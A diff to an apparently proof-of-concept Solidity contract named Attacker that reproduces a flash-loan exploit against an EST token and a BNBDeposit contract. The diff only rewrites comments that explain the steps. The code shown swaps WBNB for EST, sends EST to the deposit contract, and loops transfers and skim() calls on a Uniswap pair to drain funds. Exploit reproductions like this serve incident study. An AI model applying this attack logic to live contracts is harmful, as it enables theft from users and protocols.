@@ -131,14 +131,14 @@ contract Attacker is IMoolahFlashLoanCallback {
         // Step 2: Swap 400 WBNB for EST tokens
         _swapToken(address(bnbDeposit), WBNB_ADDR, EST, 400 ether);
 
-        // Step 3: Send 1 EST to BNBDeposit to desync its internal state
+        // Step 3: Sending 1 EST to BNBDeposit claims the EST reward    
         est.transfer(address(bnbDeposit), 1 ether);
 
         // Step 4: Swap remaining WBNB for more EST
         _swapToken(address(bnbDeposit), WBNB_ADDR, EST, wbnb.balanceOf(address(this)));
 
-        // Step 5: Exploit skim() loop — repeatedly transfer EST to pair and skim to BNBDeposit
-        // The skim() extracts unaccounted tokens from the pair, manipulating BNBDeposit balance
+        // Step 5: each transfer to the pair counts as a sale - the next transfer burns that          
+        // amount from the pair and syncs. skim() only takes the sent EST out again.       
         for (uint256 i = 0; i < 100; i++) {
             uint256 amount = est.balanceOf(address(uniswapPair)) * 10 / 95;
             est.transfer(address(uniswapPair), amount);
